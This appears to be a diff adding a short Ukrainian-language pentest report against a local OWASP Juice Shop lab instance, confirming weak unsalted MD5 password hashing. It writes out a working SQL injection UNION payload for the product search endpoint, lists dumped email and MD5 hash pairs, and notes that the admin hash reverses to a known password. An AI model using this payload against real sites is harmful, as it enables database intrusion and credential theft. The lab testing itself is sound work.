@@ -1,0 +1,16 @@
+# F1_MD5: Слабке хешування паролів MD5 (CWE-327/916)
+Стенд: http://127.0.0.1:3000   Час: 2026-12-18 19:21
+
+== ВРАЗЛИВИЙ стенд :3000
+GET /rest/products/search?q=<UNION SELECT email,password FROM Users>
+Робочий payload: qwert')) UNION SELECT id,email,password,4,5,6,7,8,9,10 FROM Users--
+HTTP 200; вилучено пар «email : 32-символьний MD5-хеш»: 26
+    admin@juice-sh.op : 0192023a7bbd73250516f069df18b500
+    jim@juice-sh.op : e541ca7ecf72b8d1286474fc613e5e45
+    bender@juice-sh.op : 0c36e517e3fa95aabf1bbffc6744a4ef
+    bjoern.kimminich@gmail.com : 6edd9d726cbdc873c539e41ae8757b8c
+    ciso@juice-sh.op : 861917d5fa5f1172f931dc700d81a8fb
+    support@juice-sh.op : 3869433d74e3d0c86fd25562f836bc82
+32-hex без солі = MD5; admin-хеш відновлюється миттєво (md5('admin123')).
+
+ВИСНОВОК: вразливість підтверджено на :3000: True
